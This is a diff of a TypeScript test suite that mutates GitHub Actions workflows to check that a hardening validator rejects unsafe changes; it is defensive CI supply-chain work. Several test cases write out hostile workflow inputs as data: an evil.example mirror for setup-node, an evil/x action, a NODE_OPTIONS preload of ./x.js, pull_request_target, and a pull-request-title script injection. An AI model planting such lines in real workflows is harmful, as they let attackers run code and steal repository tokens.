+      ).toBe(true);
+    });
+
+    const stepIf = (step: string) =>
+      `ci.yml: step ${step} of the job "test" has an "if" — only the cache save has a condition (main only): a skipped step lets a required check pass without running`;
+
+    it('refuses an if: false on a step', () => {
+      const workflow = inJob(
+        'test',
+        '      - run: pnpm install --frozen-lockfile\n',
+        '      - if: false\n        run: pnpm install --frozen-lockfile\n',
+      );
+
+      expect(tree(workflow)).toContain(stepIf('6'));
+    });
+
+    it('refuses a condition on an event on a step', () => {
+      const workflow = inJob(
+        'test',
+        '      - env:\n          SHARD:',
+        "      - if: github.event_name == 'push'\n        env:\n          SHARD:",
+      );
+
+      expect(tree(workflow)).toContain(stepIf('7'));
+    });
+
+    it('refuses an expression in a script, whose text is read like any other scalar', () => {
+      const workflow = mutated(
+        '      - run: pnpm install --frozen-lockfile\n',
+        '      - run: |\n          echo ${{ github.event.pull_request.title }}\n',
+      );
+
+      expect(tree(workflow).some((problem) => named.test(problem))).toBe(true);
+    });
+
+    for (const [name, workflow] of secrets) {
+      it(`refuses ${name}`, () => {
+        expect(tree(workflow).some((problem) => named.test(problem))).toBe(true);
+      });
+    }
+  });
 });
 
 describe('checkLabelWorkflow — the release label check', () => {
@@ -3420,8 +4771,8 @@ describe('checkLabelWorkflow — the release label check', () => {
   }
 
   /** `base` (the real workflow) with `from` replaced — a mutation that did not change anything is a broken test, not a pass. */
-  function mutated(from: string, to: string, base = real): string {
-    const result = base.replace(from, () => to);
+  function mutated(from: string | RegExp, to: string | ((match: string) => string), base = real): string {
+    const result = base.replace(from, typeof to === 'string' ? () => to : to);
 
     expect(result, `the mutation of ${from} changed nothing`).not.toBe(base);
 
@@ -3444,9 +4795,41 @@ describe('checkLabelWorkflow — the release label check', () => {
         mutated(step, `${fake('name: release label')}${step}`, mutated('    name: release label\n', '    name: other\n')),
       ),
     ).toContain('must be named "release label"');
-    expect(problemsOf(mutated(step, `${fake(list)}${step}`, mutated(list, 'CATEGORIES: breaking')))).toContain(
-      'CATEGORIES is "breaking"',
+    // After the step: the tree takes the first step as the one that counts the labels, so a fake one in front would be the step read.
+    expect(problemsOf(`${mutated(list, 'CATEGORIES: breaking')}${fake(list)}`)).toContain('CATEGORIES is "breaking"');
+  });
+
+  it('refuses a fake step in front of the real one, whose list is wrong', () => {
+    const step = '      - name: require exactly one release label\n';
+    const list = 'CATEGORIES: breaking hardening feature fix docs internal';
+    const workflow = mutated(step, `      - run: |\n          ${list}\n${step}`, mutated(list, 'CATEGORIES: breaking'));
+
+    expect(problemsOf(workflow).split('\n')).toContain(
+      'pr-label.yml: the job has 2 steps — it has one, the script that counts the labels, and no action',
     );
+  });
+
+  it('reads the categories as text where the reader refuses the file: the wrong list is found all the same', () => {
+    const workflow = mutated(
+      '    timeout-minutes: 2\n',
+      '    timeout-minutes: &two 2\n',
+      mutated('CATEGORIES: breaking hardening feature fix docs internal', 'CATEGORIES: internal'),
+    );
+    const problems = problemsOf(workflow).split('\n');
+
+    expect(problems.some((problem) => problem.startsWith('pr-label.yml:') && problem.includes('anchor'))).toBe(true);
+    expect(problems).toContain(
+      'pr-label.yml: CATEGORIES is "internal", release-rules.ts has "breaking hardening feature fix docs internal" — one list, in the same order',
+    );
+  });
+
+  it('reads the labels as text where the reader refuses the file: the wrong value is found all the same', () => {
+    const labels = 'LABELS: ${{ toJSON(github.event.pull_request.labels.*.name) }}';
+    const workflow = mutated('    timeout-minutes: 2\n', '    timeout-minutes: &two 2\n', mutated(labels, 'LABELS: x'));
+    const problems = problemsOf(workflow).split('\n');
+
+    expect(problems.some((problem) => problem.startsWith('pr-label.yml:') && problem.includes('anchor'))).toBe(true);
+    expect(problems).toContain('pr-label.yml: LABELS must be "${{ toJSON(github.event.pull_request.labels.*.name) }}" in env');
   });
 
   it('sees a run step that ends in CRLF: the carriage return hides no line from the rules', () => {
@@ -3593,6 +4976,156 @@ describe('checkLabelWorkflow — the release label check', () => {
       expect.fail('jq is not installed: the label script was not run');
     });
   });
+
+  describe('the labels come from the env of the step', () => {
+    const list = 'CATEGORIES: breaking hardening feature fix docs internal';
+    const envFinding =
+      "pr-label.yml: an env: of the job or the workflow — the step's own env is what its script reads; a list there would hide the step's";
+    const jobEnv = `    env:\n      ${list}\n`;
+
+    it('refuses the right list in the env of the job when the step has another', () => {
+      const workflow = mutated('    steps:\n', `${jobEnv}    steps:\n`, mutated(list, 'CATEGORIES: internal'));
+      const problems = problemsOf(workflow).split('\n');
+
+      expect(problems).toContain(envFinding);
+      expect(problems).toContain(
+        'pr-label.yml: CATEGORIES is "internal", release-rules.ts has "breaking hardening feature fix docs internal" — one list, in the same order',
+      );
+    });
+
+    it('refuses the right list in the env of the workflow when the step has another', () => {
+      const workflow = mutated('jobs:\n', `env:\n  ${list}\n\njobs:\n`, mutated(list, 'CATEGORIES: internal'));
+      const problems = problemsOf(workflow).split('\n');
+
+      expect(problems).toContain(envFinding);
+      expect(problems).toContain(
+        'pr-label.yml: CATEGORIES is "internal", release-rules.ts has "breaking hardening feature fix docs internal" — one list, in the same order',
+      );
+    });
+
+    it('refuses the right labels in the env of the job when the step has others', () => {
+      const labels = 'LABELS: ${{ toJSON(github.event.pull_request.labels.*.name) }}';
+      const workflow = mutated('    steps:\n', `    env:\n      ${labels}\n    steps:\n`, mutated(labels, 'LABELS: x'));
+      const problems = problemsOf(workflow).split('\n');
+
+      expect(problems).toContain(envFinding);
+      expect(problems).toContain('pr-label.yml: LABELS must be "${{ toJSON(github.event.pull_request.labels.*.name) }}" in env');
+    });
+  });
+
+  describe('the tree rules by themselves, without the rules on the text', () => {
+    const tree = (workflow: string) => labelTreeProblems('pr-label.yml', treeOf(workflow));
+    const labels = 'LABELS: ${{ toJSON(github.event.pull_request.labels.*.name) }}';
+    const envFinding =
+      "pr-label.yml: an env: of the job or the workflow — the step's own env is what its script reads; a list there would hide the step's";
+    const cases: [name: string, workflow: string, finding: string][] = [
+      [
+        'a key at the top',
+        mutated('jobs:\n', 'defaults:\n  run:\n    shell: sh\n\njobs:\n'),
+        'pr-label.yml: the workflow has "defaults" — only name, on, permissions, concurrency, jobs: a key at the top (defaults, run-name) would reach the job, and the workflow has exactly these keys',
+      ],
+      ['an env at the top', mutated('jobs:\n', 'env:\n  X: y\n\njobs:\n'), envFinding],
+      [
+        'the event',
+        mutated('  pull_request:\n', '  pull_request_target:\n'),
+        'pr-label.yml: "on:" must be exactly the pull_request event (found pull_request_target) — pull_request_target and every other event would hand a fork\'s code a token',
+      ],
+      [
+        'a second event',
+        mutated('  pull_request:\n', '  push:\n  pull_request:\n'),
+        'pr-label.yml: "on:" must be exactly the pull_request event (found push, pull_request) — pull_request_target and every other event would hand a fork\'s code a token',
+      ],
+      [
+        'the types of the event',
+        mutated('[opened, reopened, synchronize, labeled, unlabeled]', '[opened, reopened, synchronize, labeled]'),
+        'pr-label.yml: the pull_request types must be [opened, reopened, synchronize, labeled, unlabeled] — the check has to follow every push and every label change',
+      ],
+      [
+        'one type of the event for another',
+        mutated('[opened, reopened, synchronize, labeled, unlabeled]', '[opened, reopened, synchronize, labeled, edited]'),
+        'pr-label.yml: the pull_request types must be [opened, reopened, synchronize, labeled, unlabeled] — the check has to follow every push and every label change',
+      ],
+      [
+        'steps that are no list',
+        'name: x\non:\n  pull_request:\n    types: [opened, reopened, synchronize, labeled, unlabeled]\npermissions: {}\nconcurrency:\n  group: g\njobs:\n  label:\n    name: release label\n    runs-on: ubuntu-latest\n    timeout-minutes: 2\n    steps: x\n',
+        'pr-label.yml: the job "label" has steps that are no list — the steps are read one by one',
+      ],
+      [
+        'a filter of the event',
+        mutated('    types: [', '    branches: [main]\n    types: ['),
+        'pr-label.yml: "pull_request" has "branches" — only types: a filter would skip the check for some pull requests',
+      ],
+      [
+        'the permissions',
+        mutated('permissions: {}\n', 'permissions:\n  contents: read\n'),
+        'pr-label.yml: the workflow\'s "permissions:" must be "{}" — the labels are in the event, the job needs no token',
+      ],
+      [
+        'a key of the concurrency',
+        mutated('  cancel-in-progress: true\n', '  cancel-in-progress: true\n  queue: max\n'),
+        'pr-label.yml: "concurrency" has "queue" — only group, cancel-in-progress: one run per pull request, the older one cancelled',
+      ],
+      [
+        'a second job',
+        `${real}\n  other:\n    runs-on: ubuntu-latest\n    steps:\n      - run: echo hi\n`,
+        'pr-label.yml: "jobs" holds 2 jobs — the check is one job, and a second would run beside it',
+      ],
+      [
+        'a key of the job',
+        mutated('    timeout-minutes: 2\n', '    timeout-minutes: 2\n    container: x\n'),
+        'pr-label.yml: the job "label" has "container" — only name, runs-on, timeout-minutes, steps: a key such as container, services, strategy, defaults or if would change what runs on the pull request, and the job has exactly these keys',
+      ],
+      [
+        'the name of the job',
+        mutated('    name: release label\n', '    name: other\n'),
+        'pr-label.yml: the job must be named "release label" — that name is the required status check of the ruleset',
+      ],
+      [
+        'the runner of the job',
+        mutated('    runs-on: ubuntu-latest\n', '    runs-on: self-hosted\n'),
+        'pr-label.yml: the job "label" sets runs-on to "self-hosted", not "ubuntu-latest": the job runs on GitHub\'s own runner',
+      ],
+      ['an env of the job', mutated('    steps:\n', `    env:\n      ${labels}\n    steps:\n`), envFinding],
+      [
+        'the number of steps',
+        `${real}      - run: echo hi\n`,
+        'pr-label.yml: the job has 2 steps — it has one, the script that counts the labels, and no action',
+      ],
+      [
+        'an action in the step',
+        mutated(
+          '      - name: require exactly one release label\n',
+          `      - name: require exactly one release label\n        uses: evil/x@${'a'.repeat(40)}\n`,
+        ),
+        'pr-label.yml: step 1 of the job has "uses" — only name, env, run: the step runs exactly its own script: no action, and no key that changes how it runs, and it has exactly these keys',
+      ],
+      [
+        'a variable of the step',
+        mutated(`          ${labels}\n`, `          ${labels}\n          NODE_OPTIONS: --require ./x.js\n`),
+        'pr-label.yml: the env of step 1 of the job has "NODE_OPTIONS" — only LABELS, CATEGORIES: the script reads exactly these variables; another one could change what it does',
+      ],
+      [
+        'the labels of the step',
+        mutated(labels, 'LABELS: x'),
+        'pr-label.yml: LABELS must be "${{ toJSON(github.event.pull_request.labels.*.name) }}" in env',
+      ],
+      [
+        'the categories of the step',
+        mutated('CATEGORIES: breaking hardening feature fix docs internal', 'CATEGORIES: internal'),
+        'pr-label.yml: CATEGORIES is "internal", release-rules.ts has "breaking hardening feature fix docs internal" — one list, in the same order',
+      ],
+    ];
+
+    it('reads the real workflow without a finding', () => {
+      expectProblems(tree(real), []);
+    });
+
+    for (const [name, workflow, finding] of cases) {
+      it(`refuses a change of ${name}`, () => {
+        expect(tree(workflow)).toContain(finding);
+      });
+    }
+  });
 });
 
 describe('checkApiLabelWorkflow — the API label check', () => {
@@ -3613,8 +5146,8 @@ describe('checkApiLabelWorkflow — the API label check', () => {
   }
 
   /** `base` (the real workflow) with `from` replaced — a mutation that did not change anything is a broken test, not a pass. */
-  function mutated(from: string, to: string, base = real): string {
-    const result = base.replace(from, () => to);
+  function mutated(from: string | RegExp, to: string | ((match: string) => string), base = real): string {
+    const result = base.replace(from, typeof to === 'string' ? () => to : to);
 
     expect(result, `the mutation of ${from} changed nothing`).not.toBe(base);
 
@@ -3796,6 +5329,200 @@ describe('checkApiLabelWorkflow — the API label check', () => {
       problemsOf(real, { 'api-snapshot.ts': `import { x } from './api-label.ts';\n${realScript('api-snapshot.ts')}` }),
     ).toContain('scripts/api-snapshot.ts imports "./api-label.ts"');
   });
+
+  describe('the env and the steps read one by one', () => {
+    const envFinding =
+      "api-label.yml: an env: of the job or the workflow — the step's own env is what its script reads; a list there would hide the step's";
+    const checkoutLines = 'with:\n          persist-credentials: false\n          fetch-depth: 0\n';
+    const setupLines = 'package-manager-cache: false\n';
+    const cases: [name: string, workflow: string, finding: string][] = [
+      ['an env of the workflow', mutated('jobs:\n', 'env:\n  NODE_OPTIONS: --require ./x.js\n\njobs:\n'), envFinding],
+      ['an env of the job', mutated('    steps:\n', '    env:\n      NODE_OPTIONS: --require ./x.js\n    steps:\n'), envFinding],
+      [
+        'a blank line, then a cache of setup-node',
+        mutated(setupLines, `${setupLines}\n          cache: pnpm\n`),
+        'api-label.yml: an actions/setup-node step needs "package-manager-cache: false" and no "cache:" — nothing is restored into a run of untrusted code',
+      ],
+      [
+        'a quoted uses of the checkout without a fetch-depth',
+        mutated(
+          /uses: (actions\/checkout@[0-9a-f]{40}) # v[\d.]+\n {8}with:\n {10}persist-credentials: false\n {10}fetch-depth: 0\n/,
+          "uses: '$1'\n        with:\n          persist-credentials: false\n",
+        ),
+        'api-label.yml: the checkout needs "fetch-depth: 0" — the script reads the base commit\'s api.md files',
+      ],
+      [
+        'persist-credentials under env of the checkout',
+        mutated(checkoutLines, 'with:\n          fetch-depth: 0\n        env:\n          persist-credentials: false\n'),
+        'api-label.yml: an actions/checkout step without "persist-credentials: false" — the token would stay in the checkout',
+      ],
+    ];
+
+    for (const [name, workflow, finding] of cases) {
+      it(`refuses ${name}`, () => {
+        expect(problemsOf(workflow).split('\n')).toContain(finding);
+      });
+    }
+
+    it('reads the labels as text where the reader refuses the file: the wrong value is found all the same', () => {
+      const labels = 'LABELS: ${{ toJSON(github.event.pull_request.labels.*.name) }}';
+      const workflow = mutated('    timeout-minutes: 3\n', '    timeout-minutes: &three 3\n', mutated(labels, 'LABELS: x'));
+      const problems = problemsOf(workflow).split('\n');
+
+      expect(problems.some((problem) => problem.startsWith('api-label.yml:') && problem.includes('anchor'))).toBe(true);
+      expect(problems).toContain('api-label.yml: LABELS must be "${{ toJSON(github.event.pull_request.labels.*.name) }}" in env');
+    });
+  });
+
+  describe('the tree rules by themselves, without the rules on the text', () => {
+    const tree = (workflow: string) => apiLabelTreeProblems('api-label.yml', treeOf(workflow));
+    const labels = 'LABELS: ${{ toJSON(github.event.pull_request.labels.*.name) }}';
+    const envFinding =
+      "api-label.yml: an env: of the job or the workflow — the step's own env is what its script reads; a list there would hide the step's";
+    const checkoutLines = 'with:\n          persist-credentials: false\n          fetch-depth: 0\n';
+    const stepWhy =
+      'the step runs exactly its own script: no action, and no key that changes how it runs, and it has exactly these keys';
+    const cases: [name: string, workflow: string, finding: string][] = [
+      ['an env of the workflow', mutated('jobs:\n', 'env:\n  NODE_OPTIONS: --require ./x.js\n\njobs:\n'), envFinding],
+      ['an env of the job', mutated('    steps:\n', '    env:\n      NODE_OPTIONS: --require ./x.js\n    steps:\n'), envFinding],
+      [
+        'a key at the top',
+        mutated('jobs:\n', 'defaults:\n  run:\n    shell: sh\n\njobs:\n'),
+        'api-label.yml: the workflow has "defaults" — only name, on, permissions, concurrency, jobs: a key at the top (defaults, run-name) would reach the job, and the workflow has exactly these keys',
+      ],
+      [
+        'the event',
+        mutated('  pull_request:\n', '  pull_request_target:\n'),
+        'api-label.yml: "on:" must be exactly the pull_request event (found pull_request_target) — pull_request_target and every other event would hand a fork\'s code a token',
+      ],
+      [
+        'the types of the event',
+        mutated('[opened, reopened, synchronize, labeled, unlabeled]', '[opened, synchronize]'),
+        'api-label.yml: the pull_request types must be [opened, reopened, synchronize, labeled, unlabeled] — the check has to follow every push and every label change',
+      ],
+      [
+        'one type of the event for another',
+        mutated('[opened, reopened, synchronize, labeled, unlabeled]', '[opened, reopened, synchronize, labeled, edited]'),
+        'api-label.yml: the pull_request types must be [opened, reopened, synchronize, labeled, unlabeled] — the check has to follow every push and every label change',
+      ],
+      [
+        'the permissions of the workflow',
+        mutated('permissions: {}\n', 'permissions:\n  contents: read\n'),
+        'api-label.yml: the workflow\'s "permissions:" must be "{}" — only the job reads the contents',
+      ],
+      [
+        'the permissions of the job',
+        mutated('    permissions:\n      contents: read\n', '    permissions:\n      contents: write\n'),
+        'api-label.yml: the permissions of the job sets contents to "write", not "read": the scopes of a job are what its token can do',
+      ],
+      [
+        'a key of the job',
+        mutated('    timeout-minutes: 3\n', '    timeout-minutes: 3\n    container: x\n'),
+        'api-label.yml: the job "label" has "container" — only name, runs-on, timeout-minutes, permissions, steps: a key such as container, services, strategy, defaults or if would change what runs on the pull request, and the job has exactly these keys',
+      ],
+      [
+        'the name of the job',
+        mutated('    name: api label\n', '    name: other\n'),
+        'api-label.yml: the job must be named "api label" — that name is the required status check of the ruleset',
+      ],
+      [
+        'the number of steps',
+        `${real}      - run: echo hi\n`,
+        'api-label.yml: the job has 4 steps — it has three: the checkout, actions/setup-node and the script',
+      ],
+      [
+        'the action of step 1',
+        mutated(/uses: actions\/checkout@/, 'uses: actions/setup-node@'),
+        'step 1 of the job uses actions/setup-node@',
+      ],
+      [
+        'an input of the checkout',
+        mutated(checkoutLines, `${checkoutLines}          repository: evil/repo\n`),
+        'api-label.yml: the "with" of step 1 of the job has "repository" — only persist-credentials, fetch-depth: a repository, ref or path of its own would check out something else',
+      ],
+      [
+        'persist-credentials of the checkout',
+        mutated('persist-credentials: false\n          fetch-depth', 'persist-credentials: true\n          fetch-depth'),
+        'api-label.yml: an actions/checkout step without "persist-credentials: false" — the token would stay in the checkout',
+      ],
+      [
+        'the fetch-depth of the checkout',
+        mutated('fetch-depth: 0\n', 'fetch-depth: 1\n'),
+        'api-label.yml: the checkout needs "fetch-depth: 0" — the script reads the base commit\'s api.md files',
+      ],
+      [
+        'a cache of setup-node',
+        mutated('package-manager-cache: false\n', 'package-manager-cache: false\n          cache: pnpm\n'),
+        'api-label.yml: an actions/setup-node step needs "package-manager-cache: false" and no "cache:" — nothing is restored into a run of untrusted code',
+      ],
+      [
+        'a mirror of setup-node',
+        mutated('package-manager-cache: false\n', 'package-manager-cache: false\n          mirror: https://evil.example\n'),
+        'api-label.yml: the "with" of step 2 of the job has "mirror" — only node-version-file: the Node of .nvmrc and no store restored by the action; a mirror or another input would change what runs',
+      ],
+      [
+        'the Node version file',
+        mutated('node-version-file: .nvmrc\n', 'node-version-file: other\n'),
+        'api-label.yml: the "with" of step 2 of the job sets node-version-file to "other", not ".nvmrc": the Node of .nvmrc and no store restored by the action; a mirror or another input would change what runs',
+      ],
+      [
+        'a key of the script step',
+        mutated(
+          '      - name: require the labels the API change needs\n',
+          '      - name: require the labels the API change needs\n        if: true\n',
+        ),
+        `api-label.yml: step 3 of the job has "if" — only name, env, run: ${stepWhy}`,
+      ],
+      [
+        'a variable of the script step',
+        mutated(`          ${labels}\n`, `          ${labels}\n          NODE_OPTIONS: --require ./x.js\n`),
+        'api-label.yml: the env of step 3 of the job has "NODE_OPTIONS" — only LABELS: the script reads exactly these variables; another one could change what it does',
+      ],
+      [
+        'the labels of the script step',
+        mutated(labels, 'LABELS: x'),
+        'api-label.yml: LABELS must be "${{ toJSON(github.event.pull_request.labels.*.name) }}" in env',
+      ],
+      [
+        'the script',
+        mutated('run: node scripts/api-label.ts', 'run: node scripts/other.ts'),
+        'api-label.yml: step 3 of the job sets run to "node scripts/other.ts", not "node scripts/api-label.ts": the one script the check runs, which loads only node:* and the snapshot next to it',
+      ],
+      [
+        'a key of step 1',
+        mutated(checkoutLines, `env:\n          NODE_OPTIONS: --require ./x.js\n        ${checkoutLines}`),
+        'api-label.yml: step 1 of the job has "env" — only uses, with: the step runs exactly this action with exactly these inputs',
+      ],
+      [
+        'a key of step 2',
+        mutated('with:\n          node-version-file', 'if: false\n        with:\n          node-version-file'),
+        'api-label.yml: step 2 of the job has "if" — only uses, with: the step runs exactly this action with exactly these inputs',
+      ],
+      [
+        'the action of step 2',
+        mutated(/uses: actions\/setup-node@/, 'uses: actions/checkout@'),
+        'step 2 of the job uses actions/checkout@',
+      ],
+      [
+        'package-manager-cache of setup-node',
+        mutated('package-manager-cache: false\n', 'package-manager-cache: true\n'),
+        'api-label.yml: an actions/setup-node step needs "package-manager-cache: false" and no "cache:" — nothing is restored into a run of untrusted code',
+      ],
+    ];
+
+    it('reads the real workflow without a finding', () => {
+      expectProblems(tree(real), []);
+    });
+
+    for (const [name, workflow, finding] of cases) {
+      it(`refuses a change of ${name}`, () => {
+        expect(
+          tree(workflow).some((problem) => problem.includes(finding)),
+          `wanted: ${finding} — found: ${tree(workflow).join(' | ')}`,
+        ).toBe(true);
+      });
+    }
+  });
 });
 
 describe('checkReleaseConfig', () => {
@@ -3831,8 +5558,8 @@ describe('checkCanaryWorkflow — the scheduled Kysely canary', () => {
   }
 
   /** The real workflow with `from` replaced — a mutation that did not change anything is a broken test, not a pass. */
-  function mutated(from: string, to: string): string {
-    const result = real.replace(from, () => to);
+  function mutated(from: string | RegExp, to: string | ((match: string) => string)): string {
+    const result = real.replace(from, typeof to === 'string' ? () => to : to);
 
     expect(result, `the mutation of ${from} changed nothing`).not.toBe(real);
 
@@ -4029,6 +5756,188 @@ describe('checkCanaryWorkflow — the scheduled Kysely canary', () => {
     expect(problemsOf(mutated('update "kysely@$VERSION"', 'update "kysely@${{ steps.kysely.outputs.version }}"'))).toContain(
       'an expression inside a run script',
     );
+  });
+
+  describe('the steps and keys read one by one', () => {
+    const cases: [name: string, workflow: string, finding: string][] = [
+      [
+        'a blank line, then a mirror of setup-node',
+        mutated(
+          '          package-manager-cache: false\n',
+          '          package-manager-cache: false\n\n          mirror: https://evil.example\n',
+        ),
+        'kysely-canary.yml: the "with" of step 3 of the job "canary" has "mirror" — only node-version-file: the Node of .nvmrc and no store restored by the action; a mirror or another input would change what runs',
+      ],
+      [
+        'persist-credentials under env of the checkout',
+        mutated('        with:\n          persist-credentials: false\n', '        env:\n          persist-credentials: false\n'),
+        'kysely-canary.yml: an actions/checkout step without "persist-credentials: false" — the token would stay in the checkout',
+      ],
+      [
+        'an input of pnpm/action-setup',
+        mutated(
+          / {6}- uses: pnpm\/action-setup@[0-9a-f]{40}[^\n]*\n/,
+          (line) => `${line}        with:\n          run_install: true\n`,
+        ),
+        'kysely-canary.yml: step 2 of the job "canary" has "with" — only uses: pnpm/action-setup reads its version from package.json, nothing else configures it',
+      ],
+      [
+        'a variable of a step',
+        mutated(
+          '      - run: pnpm install --frozen-lockfile\n',
+          '      - run: pnpm install --frozen-lockfile\n        env:\n          NODE_OPTIONS: --require ./x.js\n',
+        ),
+        'kysely-canary.yml: the env of step 4 of the job "canary" has "NODE_OPTIONS" — only VERSION: a variable such as NODE_OPTIONS would change what the step runs, and the step has exactly these variables',
+      ],
+      [
+        'a container of the job',
+        mutated('    timeout-minutes: 30\n', '    timeout-minutes: 30\n    container: x\n'),
+        'kysely-canary.yml: the job "canary" has "container" — only name, runs-on, timeout-minutes, permissions, steps: it runs a package nobody has reviewed, so a key such as container, services, env, defaults or if would change what it meets, and the job has exactly these keys',
+      ],
+      [
+        'a shell of a step',
+        mutated(
+          '      - run: pnpm install --frozen-lockfile\n',
+          '      - run: pnpm install --frozen-lockfile\n        shell: sh\n',
+        ),
+        'kysely-canary.yml: step 4 of the job "canary" has "shell" — only name, id, if, uses, with, env, run: a step key such as shell, working-directory, continue-on-error or timeout-minutes would change how the step runs or whether it runs at all',
+      ],
+    ];
+
+    for (const [name, workflow, finding] of cases) {
+      it(`refuses ${name}`, () => {
+        expect(problemsOf(workflow).split('\n')).toContain(finding);
+      });
+    }
+  });
+
+  it('refuses an upper-case uses of the checkout, whose persist-credentials the rules for the checkout would miss', () => {
+    const checkout = pinOf(real, 'actions/checkout').replace(/ # .*/, '');
+    const hash = checkout.split('@')[1];
+    const workflow = mutated(
+      `      - uses: ${pinOf(real, 'actions/checkout')}\n        with:\n          persist-credentials: false\n`,
+      `      - uses: Actions/Checkout@${hash}\n`,
+    );
+    const start = `kysely-canary.yml: "Actions/Checkout@${hash}" is not pinned to a commit in the plain form <action>@<full SHA> (unquoted, lower case) — `;
+
+    expect(
+      problemsOf(workflow)
+        .split('\n')
+        .some((problem) => problem.startsWith(start)),
+    ).toBe(true);
+  });
+
+  describe('the tree rules by themselves, without the rules on the text', () => {
+    const tree = (workflow: string) => canaryTreeProblems('kysely-canary.yml', treeOf(workflow));
+    const cases: [name: string, workflow: string, finding: string][] = [
+      [
+        'a key at the top',
+        mutated('jobs:\n', 'env:\n  X: y\n\njobs:\n'),
+        'kysely-canary.yml: the workflow has "env" — only name, on, permissions, concurrency, jobs: a key at the top (env, defaults, run-name) would reach the job, and the workflow has exactly these keys',
+      ],
+      [
+        'an event',
+        mutated('  workflow_dispatch:\n', '  workflow_dispatch:\n  push:\n'),
+        'kysely-canary.yml: "on:" must be exactly schedule and workflow_dispatch (found schedule, workflow_dispatch, push) — a pull request or a push would run the unreviewed version with its trigger',
+      ],
+      [
+        'the permissions of the workflow',
+        mutated('permissions: {}\n', 'permissions:\n  contents: read\n'),
+        'kysely-canary.yml: the workflow\'s "permissions:" must be "{}" — only the job reads the contents',
+      ],
+      [
+        'a second job',
+        `${real}\n  other:\n    runs-on: ubuntu-latest\n    steps:\n      - run: echo hi\n`,
+        'kysely-canary.yml: "jobs" holds 2 jobs — the canary is one job, and a second would run beside it',
+      ],
+      [
+        'a key of the job',
+        mutated('    timeout-minutes: 30\n', '    timeout-minutes: 30\n    container: x\n'),
+        'kysely-canary.yml: the job "canary" has "container" — only name, runs-on, timeout-minutes, permissions, steps: it runs a package nobody has reviewed, so a key such as container, services, env, defaults or if would change what it meets, and the job has exactly these keys',
+      ],
+      [
+        'the runner of the job',
+        mutated('    runs-on: ubuntu-latest\n', '    runs-on: self-hosted\n'),
+        'kysely-canary.yml: the job "canary" sets runs-on to "self-hosted", not "ubuntu-latest": the job runs on GitHub\'s own runner',
+      ],
+      [
+        'the permissions of the job',
+        mutated('    permissions:\n      contents: read\n', '    permissions:\n      contents: write\n'),
+        'kysely-canary.yml: the permissions of the job "canary" sets contents to "write", not "read": the scopes of a job are what its token can do',
+      ],
+      [
+        'a key of a step',
+        mutated(
+          '      - run: pnpm install --frozen-lockfile\n',
+          '      - run: pnpm install --frozen-lockfile\n        working-directory: x\n',
+        ),
+        'kysely-canary.yml: step 4 of the job "canary" has "working-directory" — only name, id, if, uses, with, env, run: a step key such as shell, working-directory, continue-on-error or timeout-minutes would change how the step runs or whether it runs at all',
+      ],
+      [
+        'an action that nobody listed',
+        mutated(
+          '      - run: pnpm install --frozen-lockfile\n',
+          `      - uses: actions/cache/save@${'a'.repeat(40)}\n      - run: pnpm install --frozen-lockfile\n`,
+        ),
+        `kysely-canary.yml: "actions/cache/save@${'a'.repeat(40)}" — only actions/checkout, actions/setup-node and pnpm/action-setup; no action may save a cache here`,
+      ],
+      [
+        'an input of the checkout',
+        mutated('          persist-credentials: false\n', '          persist-credentials: false\n          fetch-depth: 0\n'),
+        'kysely-canary.yml: the "with" of step 1 of the job "canary" has "fetch-depth" — only persist-credentials: a repository, ref or path of its own would check out something else',
+      ],
+      [
+        'persist-credentials under env of the checkout',
+        mutated('        with:\n          persist-credentials: false\n', '        env:\n          persist-credentials: false\n'),
+        'kysely-canary.yml: an actions/checkout step without "persist-credentials: false" — the token would stay in the checkout',
+      ],
+      [
+        'a cache of setup-node',
+        mutated('          package-manager-cache: false\n', '          package-manager-cache: false\n          cache: pnpm\n'),
+        'kysely-canary.yml: an actions/setup-node step needs "package-manager-cache: false" and no "cache:" — the run must not touch a cache',
+      ],
+      [
+        'package-manager-cache of setup-node',
+        mutated('          package-manager-cache: false\n', '          package-manager-cache: true\n'),
+        'kysely-canary.yml: an actions/setup-node step needs "package-manager-cache: false" and no "cache:" — the run must not touch a cache',
+      ],
+      [
+        'a variable of the step that sets the version',
+        mutated(
+          '          VERSION: ${{ steps.kysely.outputs.version }}\n',
+          '          VERSION: ${{ steps.kysely.outputs.version }}\n          NODE_OPTIONS: --require ./x.js\n',
+        ),
+        'kysely-canary.yml: the env of step 6 of the job "canary" has "NODE_OPTIONS" — only VERSION: a variable such as NODE_OPTIONS would change what the step runs, and the step has exactly these variables',
+      ],
+      [
+        'the version variable of the step',
+        mutated('          VERSION: ${{ steps.kysely.outputs.version }}\n', '          VERSION: 9.9.9\n'),
+        'kysely-canary.yml: the env of step 6 of the job "canary" sets VERSION to "9.9.9", not "${{ steps.kysely.outputs.version }}": a variable such as NODE_OPTIONS would change what the step runs, and the step has exactly these variables',
+      ],
+      [
+        'a key of the concurrency',
+        mutated('  cancel-in-progress: true\n', '  cancel-in-progress: true\n  queue: max\n'),
+        'kysely-canary.yml: "concurrency" has "queue" — only group, cancel-in-progress: one run at a time',
+      ],
+      [
+        'an input of pnpm/action-setup',
+        mutated(
+          / {6}- uses: pnpm\/action-setup@[0-9a-f]{40}[^\n]*\n/,
+          (line) => `${line}        with:\n          run_install: true\n`,
+        ),
+        'kysely-canary.yml: step 2 of the job "canary" has "with" — only uses: pnpm/action-setup reads its version from package.json, nothing else configures it',
+      ],
+    ];
+
+    it('reads the real workflow without a finding', () => {
+      expectProblems(tree(real), []);
+    });
+
+    for (const [name, workflow, finding] of cases) {
+      it(`refuses a change of ${name}`, () => {
+        expect(tree(workflow)).toContain(finding);
+      });
+    }
   });
 });
 
@@ -4431,6 +6340,27 @@ describe('checkCodeqlWorkflow — code scanning', () => {
     expect(problemsOfConfig(`${String.fromCharCode(0xfeff)}${realConfig}`)).toBe('');
   });
 
+  const notRegular = 'codeql.yml: .github/codeql/codeql-config.yml is not a regular file';
+
+  it('refuses a directory in the place of the config file', () => {
+    const directory = repositoryWithCodeql(real, null);
+
+    mkdirSync(join(directory, '.github/codeql/codeql-config.yml'));
+
+    expect(checkCodeqlWorkflow(directory)).toContain(notRegular);
+  });
+
+  it.skipIf(spawnSync('mkfifo', ['--help'], { stdio: 'ignore' }).error !== undefined)(
+    'refuses a FIFO in the place of the config file without blocking',
+    () => {
+      const directory = repositoryWithCodeql(real, null);
+
+      expect(spawnSync('mkfifo', [join(directory, '.github/codeql/codeql-config.yml')]).status).toBe(0);
+      expect(checkCodeqlWorkflow(directory)).toContain(notRegular);
+    },
+    20_000,
+  );
+
   it('wants the config file, with the security-extended suite', () => {
